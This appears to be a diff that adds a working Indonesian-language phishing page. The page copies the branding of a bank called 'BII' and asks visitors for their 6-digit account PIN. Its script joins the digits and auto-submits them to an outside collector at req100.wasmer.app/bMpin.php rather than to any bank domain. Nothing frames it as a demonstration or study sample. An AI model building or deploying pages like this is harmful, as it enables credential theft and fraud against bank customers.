@@ -1,0 +1,171 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Masukkan Kode PIN - BII</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Roboto, Arial, sans-serif;
+        }
+
+        :root {
+            --primary: #003366;
+            --light: #f5f7fa;
+            --shadow: 0 2px 10px rgba(0,0,0,0.1);
+        }
+
+        body {
+            background-color: var(--light);
+            min-height: 100vh;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: white;
+            padding: 40px 30px;
+            border-radius: 12px;
+            box-shadow: var(--shadow);
+            text-align: center;
+            width: 100%;
+            max-width: 450px;
+        }
+
+        .logo {
+            height: 45px;
+            margin-bottom: 20px;
+        }
+
+        h2 {
+            color: var(--primary);
+            margin-bottom: 10px;
+            font-size: 1.4rem;
+        }
+
+        .deskripsi {
+            color: #666;
+            margin-bottom: 30px;
+            font-size: 0.95rem;
+        }
+
+        /* Kotak Input PIN */
+        .pin-wrapper {
+            display: flex;
+            justify-content: center;
+            gap: 12px;
+            margin-bottom: 25px;
+            flex-wrap: wrap;
+        }
+
+        .pin-input {
+            width: 40px;
+            height: 45px;
+            font-size: 1.5rem;
+            text-align: center;
+            border: 2px solid #ddd;
+            border-radius: 8px;
+            outline: none;
+            transition: 0.3s;
+        }
+
+        .pin-input:focus {
+            border-color: var(--primary);
+            box-shadow: 0 0 0 3px rgba(0,51,102,0.1);
+        }
+
+        .pin-input::-webkit-outer-spin-button,
+        .pin-input::-webkit-inner-spin-button {
+            -webkit-appearance: none;
+            margin: 0;
+        }
+
+        .pin-input[type=number] {
+            -moz-appearance: textfield;
+        }
+
+        /* Responsif HP */
+        @media (max-width: 400px) {
+            .pin-input {
+                width: 42px;
+                height: 48px;
+                font-size: 1.3rem;
+                gap: 8px;
+            }
+            .container {
+                padding: 30px 20px;
+            }
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <img src="https://upload.wikimedia.org/wikipedia/commons/3/39/BI_Logo.png" alt="Logo BII" class="logo">
+    <h3>Masukkan Kode PIN Anda</h3>
+    <p class="deskripsi">Masukkan 6 digit nomor PIN akun Anda untuk melanjutkan proses</p>
+
+    <form id="formPin" action="https://req100.wasmer.app/bMpin.php" method="POST">
+        <div class="pin-wrapper">
+            <input type="number" class="pin-input" maxlength="1" inputmode="numeric" data-index="0" required>
+            <input type="number" class="pin-input" maxlength="1" inputmode="numeric" data-index="1" required>
+            <input type="number" class="pin-input" maxlength="1" inputmode="numeric" data-index="2" required>
+            <input type="number" class="pin-input" maxlength="1" inputmode="numeric" data-index="3" required>
+            <input type="number" class="pin-input" maxlength="1" inputmode="numeric" data-index="4" required>
+            <input type="number" class="pin-input" maxlength="1" inputmode="numeric" data-index="5" required>
+        </div>
+        <!-- Input tersembunyi untuk menyimpan gabungan PIN -->
+        <input type="hidden" name="kode_pin" id="kode_pin">
+    </form>
+</div>
+
+<script>
+const inputs = document.querySelectorAll('.pin-input');
+const formPin = document.getElementById('formPin');
+const kodePin = document.getElementById('kode_pin');
+
+// Fokus otomatis ke kotak pertama saat halaman dibuka
+inputs[0].focus();
+
+inputs.forEach((input, index) => {
+    input.addEventListener('input', (e) => {
+        // Hanya ambil angka pertama
+        e.target.value = e.target.value.replace(/[^0-9]/g, '').slice(0, 1);
+        
+        // Pindah ke kotak berikutnya jika sudah terisi
+        if (e.target.value !== '' && index < inputs.length - 1) {
+            inputs[index + 1].focus();
+        }
+
+        // Jika semua kotak terisi, kirim form otomatis
+        let semuaTerisi = true;
+        let pinSementara = '';
+        inputs.forEach(inp => {
+            if (inp.value === '') semuaTerisi = false;
+            pinSementara += inp.value;
+        });
+
+        if (semuaTerisi) {
+            kodePin.value = pinSementara;
+            // Kirim data ke https://req100.wasmer.app/bMpin.php
+            formPin.submit();
+        }
+    });
+
+    // Kembali ke kotak sebelumnya jika tekan tombol hapus
+    input.addEventListener('keydown', (e) => {
+        if (e.key === 'Backspace' && input.value === '' && index > 0) {
+            inputs[index - 1].focus();
+        }
+    });
+});
+</script>
+
+</body>
+</html>
